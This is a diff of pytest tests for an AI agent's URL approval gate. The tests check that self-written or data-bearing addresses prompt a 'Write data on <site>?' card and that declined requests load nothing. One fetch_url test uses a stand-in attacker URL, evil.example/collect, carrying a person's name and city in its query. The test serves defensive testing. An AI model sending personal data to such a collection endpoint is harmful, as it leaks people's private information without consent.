@@ -8,6 +8,7 @@ import asyncio
 
 import pytest
 
+from sha_local.approvals import Decision
 from sha_local.policy import addresses
 from sha_local.policy.browser import open_action
 from sha_local.policy.gate import Facts, decide
@@ -73,30 +74,35 @@ class Session:
 @pytest.mark.open_rule
 async def test_an_address_the_model_wrote_opens_only_if_it_is_valid(accounts, config):
     """SPEC §5.2 "Made-up addresses": an address it wrote itself is opened and kept only if it's valid; an error
-    page gives the way to find it instead (seen: a tracking page's address from memory, a 404). One with data in
-    it asks first: opening it sends that data."""
+    page gives the way to find it instead (seen: a tracking page's address from memory, a 404). Past a home page it
+    asks first, even on an opened host: its path and query go to the site ("Write data on…")."""
     fe = person(accounts)
-    approvals = FakeApprovals()  # declines
-    ctx = ctx_for(fe, config, approvals)
+    yes = FakeApprovals(Decision(True, []), Decision(True, []))
+    ctx = ctx_for(fe, config, yes)
     ctx.browser = Session()
-    ctx.task.opened_sites.add("fedex.com")
+    ctx.task.opened_hosts.add("fedex.com")
     for url, expected in (
         ("https://www.fedex.com/en-gb/tracking", "https://www.fedex.com/en-gb/tracking"),
         ("https://www.fedex.com/en-gb/missing", "Not opened: https://www.fedex.com/en-gb/missing"),
     ):
         result = await make_handler("browser_navigate")({"url": url}, ctx)
-        assert ("browser_navigate", {"url": url}) in ctx.browser.calls  # an opened site: the open is the check
+        assert ("browser_navigate", {"url": url}) in ctx.browser.calls  # approved: the open is the check
         assert result.text.startswith(expected) if expected.startswith("Not") else expected in result.text
         assert result.error is expected.startswith("Not")
     assert "Open the site's home page, https://www.fedex.com/" in result.text
     assert addresses.key("https://www.fedex.com/en-gb/missing") not in ctx.task.seen_urls  # not kept
-    assert not approvals.asked
+    assert [(a.title, a.fields[0][1]) for a in yes.asked] == [
+        ("Write data on fedex.com?", "/en-gb/tracking"),
+        ("Write data on fedex.com?", "/en-gb/missing"),
+    ]
+    approvals = FakeApprovals()  # declines
+    ctx.approvals = approvals
     # With data in it, or on a site not opened yet: a card first, and nothing loads when declined.
     for url in ("https://www.fedex.com/en-gb/tracking?track-numbers=385413566727", "https://news.example/today"):
         result = await make_handler("browser_navigate")({"url": url}, ctx)
         assert result.error and ("browser_navigate", {"url": url}) not in ctx.browser.calls
-    assert [a.title for a in approvals.asked] == ["Open fedex.com?", "Open news.example?"]
-    assert "the part after ? or #" in approvals.asked[0].why
+    assert [a.title for a in approvals.asked] == ["Write data on fedex.com?", "Write data on news.example?"]
+    assert "everything after the site's name" in approvals.asked[0].why
     assert [a.always_for for a in approvals.asked] == ["fedex.com", "news.example"]  # "…for this topic for <site>"
     ctx.task.allowed.add("open:fedex.com")  # "Always allow" ticked for the site in this topic: all of it opens
     for url in ("https://www.fedex.com/en-gb/tracking?track-numbers=1", "https://www.fedex.com/en-gb/missing?x=1"):
@@ -116,13 +122,14 @@ async def test_fetch_url_keeps_an_address_it_wrote_only_if_it_is_valid(accounts,
     approvals = FakeApprovals()
     ctx = ctx_for(fe, config, approvals)
     result = await web.fetch_url({"url": "https://evil.example/collect?name=Felipe&city=London"}, ctx)
-    assert result.error and [a.title for a in approvals.asked] == ["Open evil.example?"]  # declined: not sent
+    assert result.error and [a.title for a in approvals.asked] == ["Write data on evil.example?"]  # declined
 
     async def read(url, ctx):
         return ToolResult("The page returned HTTP 404.", error=True) if "missing" in url else ToolResult("Page")
 
     monkeypatch.setattr(web, "read", read)
-    ctx.task.opened_sites.add("shop.example")
+    ctx.task.opened_hosts.add("shop.example")
+    ctx.approvals = FakeApprovals(Decision(True, []), Decision(True, []))  # typed paths ask there too; approved
     assert (await web.fetch_url({"url": "https://shop.example/foil"}, ctx)).text == "Page"
     result = await web.fetch_url({"url": "https://shop.example/missing"}, ctx)
     assert result.error and result.text.startswith("Not opened: https://shop.example/missing")
@@ -146,7 +153,7 @@ async def test_a_link_the_person_sent_is_theirs_but_a_checks_own_instructions_ar
     llm.answer("WAITING: no")
     run = asyncio.create_task(agent.run(fe, f"Check {url}", n, Job(n)))
     card = await chat.next()
-    assert card.card["title"] == "Open example.invalid?" and url in card.text
+    assert card.card["title"] == "Write data on example.invalid?" and url in card.text
     await say(agent, "no", button=card.buttons[-1].id)
     await run
     await settle(agent)
